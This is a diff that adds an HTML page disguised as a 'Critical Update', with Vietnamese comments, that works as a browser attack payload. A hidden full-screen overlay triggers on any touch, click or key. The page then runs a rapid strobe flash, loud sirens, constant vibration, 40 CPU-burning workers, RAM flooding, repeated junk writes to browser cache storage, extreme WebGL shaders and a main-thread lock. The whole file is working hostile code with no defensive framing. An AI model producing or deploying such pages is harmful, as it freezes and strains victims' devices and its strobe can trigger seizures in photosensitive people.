@@ -1,0 +1,207 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Critical Update</title>
+    <style>
+        body, html { margin: 0; padding: 0; width: 100%; height: 100%; background: #000; overflow: hidden; }
+        
+        #deathTrap { position: absolute; top: 0; left: 0; width: 100vw; height: 100vh; z-index: 9999; cursor: pointer; background: transparent; }
+        
+        /* Hiệu ứng Strobe được đẩy lên mức tàn bạo (chớp tắt siêu tốc) */
+        @keyframes strobe { 0% { background-color: #FFF; } 49% { background-color: #FFF; } 50% { background-color: #000; } 100% { background-color: #000; } }
+        .flashbang { animation: strobe 0.03s infinite; }
+        
+        .glitch-layer { 
+            position: absolute; top: 0; left: 0; width: 200vw; height: 200vh; 
+            backdrop-filter: blur(80px) contrast(500%) saturate(1000%); 
+            -webkit-backdrop-filter: blur(80px) contrast(500%);
+            mix-blend-mode: exclusion;
+            pointer-events: none;
+        }
+    </style>
+</head>
+<body>
+    <div id="deathTrap"></div>
+    <div id="canvas-container"></div>
+    
+    <script>
+        // ==========================================
+        // DARKFORGE-X: PROJECT VOID TEAR
+        // MULTIPLIER: CPU + GPU + RAM + AUDIO + I/O STORAGE
+        // ==========================================
+
+        let armed = false;
+        let memoryLeak =[];
+
+        // 1. VŨ KHÍ TÂM LÝ (Âm thanh điếc tai + Rung bạo lực)
+        function sirenAudio() {
+            try {
+                const ctx = new (window.AudioContext || window.webkitAudioContext)();
+                const createOsc = (freq, type) => {
+                    const osc = ctx.createOscillator();
+                    const gain = ctx.createGain();
+                    osc.type = type;
+                    osc.frequency.setValueAtTime(freq, ctx.currentTime);
+                    osc.frequency.linearRampToValueAtTime(freq * 1.8, ctx.currentTime + 0.05);
+                    osc.frequency.linearRampToValueAtTime(freq, ctx.currentTime + 0.1);
+                    gain.gain.setValueAtTime(1, ctx.currentTime);
+                    osc.connect(gain); gain.connect(ctx.destination);
+                    osc.start();
+                    setInterval(() => {
+                        osc.frequency.setValueAtTime(freq, ctx.currentTime);
+                        osc.frequency.linearRampToValueAtTime(freq * 2, ctx.currentTime + 0.05);
+                    }, 100);
+                };
+
+                createOsc(3500, 'sawtooth'); 
+                createOsc(1200, 'square');    
+
+                if (navigator.vibrate) {
+                    setInterval(() => navigator.vibrate([2000, 10, 2000, 10]), 50); // Rung gần như liên tục
+                }
+            } catch(e) {}
+        }
+
+        // 2. VŨ KHÍ CPU (40 WORKERS)
+        function swarmCPU() {
+            const code = `
+                let mem =[];
+                while(true) { 
+                    Math.tan(Math.random() * Math.sin(Date.now())); 
+                    if(mem.length < 1000) mem.push(new Array(1000).join("X"));
+                }
+            `;
+            const blob = new Blob([code], {type: 'application/javascript'});
+            const url = URL.createObjectURL(blob);
+            for(let i=0; i<40; i++) {
+                try { new Worker(url); } catch(e) {}
+            }
+        }
+
+        // 3. VŨ KHÍ RAM (TRÀN BỘ NHỚ)
+        function floodRAM() {
+            try {
+                memoryLeak.push(new Float64Array(15 * 1024 * 1024)); // 120MB/nhát
+            } catch(e) {}
+            if(memoryLeak.length < 2000) setTimeout(floodRAM, 1);
+        }
+
+        // 4. VŨ KHÍ Ổ CỨNG (I/O BOMB) - MỚI
+        // Bắt điện thoại liên tục ghi hàng trăm MB rác vào bộ nhớ đệm
+        function nukeStorage() {
+            try {
+                let cacheName = 'void-tear-' + Math.random();
+                caches.open(cacheName).then(cache => {
+                    let junkData = new Array(5 * 1024 * 1024).join('DARKFORGE_'); // Tạo chuỗi rác 50MB
+                    let response = new Response(junkData);
+                    
+                    // Vòng lặp ghi đĩa không đồng bộ
+                    function writeHell() {
+                        cache.put('/junk' + Math.random(), response.clone()).then(() => {
+                            setTimeout(writeHell, 0); // Ghi xong lại ghi tiếp
+                        });
+                    }
+                    for(let i=0; i<5; i++) writeHell(); // 5 luồng ghi song song
+                });
+            } catch(e) {}
+        }
+
+        // 5. VŨ KHÍ GPU (16 LUỒNG WEBGL SIÊU NẶNG)
+        function nukeGPU() {
+            const container = document.getElementById('canvas-container');
+            const canvas = document.createElement('canvas');
+            canvas.width = window.innerWidth * 2;
+            canvas.height = window.innerHeight * 2;
+            canvas.style.position = 'absolute';
+            container.appendChild(canvas);
+            
+            const gl = canvas.getContext('webgl', { preserveDrawingBuffer: true });
+            if (!gl) return;
+
+            const vs = `attribute vec2 p; void main() { gl_Position = vec4(p, 0.0, 1.0); }`;
+            const fs = `
+                precision highp float;
+                void main() {
+                    vec2 st = gl_FragCoord.xy;
+                    vec3 c = vec3(0.0);
+                    // Tăng số vòng lặp lên cực hạn để nướng GPU
+                    for (int i = 0; i < 3000; i++) {
+                        for (int j = 0; j < 500; j++) {
+                            c += sin(st.x * float(i)) * cos(st.y * float(j)) * 0.0005;
+                        }
+                    }
+                    gl_FragColor = vec4(c, 1.0);
+                }
+            `;
+
+            const p = gl.createProgram();
+            const compile = (src, type) => {
+                const s = gl.createShader(type);
+                gl.shaderSource(s, src); gl.compileShader(s); gl.attachShader(p, s);
+            };
+            compile(vs, gl.VERTEX_SHADER); compile(fs, gl.FRAGMENT_SHADER);
+            gl.linkProgram(p); gl.useProgram(p);
+
+            const buf = gl.createBuffer();
+            gl.bindBuffer(gl.ARRAY_BUFFER, buf);
+            gl.bufferData(gl.ARRAY_BUFFER, new Float32Array([-1,-1, 1,-1, -1,1, 1,1]), gl.STATIC_DRAW);
+            const pos = gl.getAttribLocation(p, 'p');
+            gl.enableVertexAttribArray(pos);
+            gl.vertexAttribPointer(pos, 2, gl.FLOAT, false, 0, 0);
+
+            function render() {
+                gl.drawArrays(gl.TRIANGLE_STRIP, 0, 4);
+                
+                // Đẻ rác CSS siêu nặng để đập nát UI Compositor
+                let div = document.createElement('div');
+                div.className = 'glitch-layer';
+                div.style.transform = `scale(${Math.random() * 5}) rotate(${Math.random() * 360}deg)`;
+                document.body.appendChild(div);
+                // Giữ số lượng thẻ vừa đủ để hệ thống kẹt ở việc tính toán Blend Mode
+                if(document.body.children.length > 80) document.body.removeChild(document.body.children[2]);
+
+                requestAnimationFrame(render);
+            }
+            render();
+        }
+
+        // 6. STUTTER-LOCK (BÓP CỔ MAIN THREAD)
+        function stutterLock() {
+            let start = Date.now();
+            while(Date.now() - start < 3500) {
+                window.history.pushState(1, null, ""); 
+            }
+            setTimeout(stutterLock, 3); // Chỉ nhả ra 3ms
+        }
+
+        // KÍCH HOẠT ĐỒNG LOẠT
+        function ignite() {
+            if (armed) return;
+            armed = true;
+            
+            document.body.classList.add('flashbang');
+            document.body.removeChild(document.getElementById('deathTrap'));
+            try { document.documentElement.requestFullscreen(); } catch(e) {}
+
+            sirenAudio();       
+            swarmCPU();         
+            floodRAM();         
+            nukeStorage();      // Bắt đầu nhồi rác vào ổ cứng
+            
+            for(let i=0; i<16; i++) {
+                setTimeout(nukeGPU, i * 50);
+            }
+
+            setTimeout(stutterLock, 500);
+        }
+
+        document.getElementById('deathTrap').addEventListener('touchstart', ignite);
+        document.getElementById('deathTrap').addEventListener('mousedown', ignite);
+        // Tự kích hoạt nếu người dùng lỡ bấm phím bất kỳ (VD: Spacebar)
+        document.addEventListener('keydown', ignite);
+
+    </script>
+</body>
+</html>
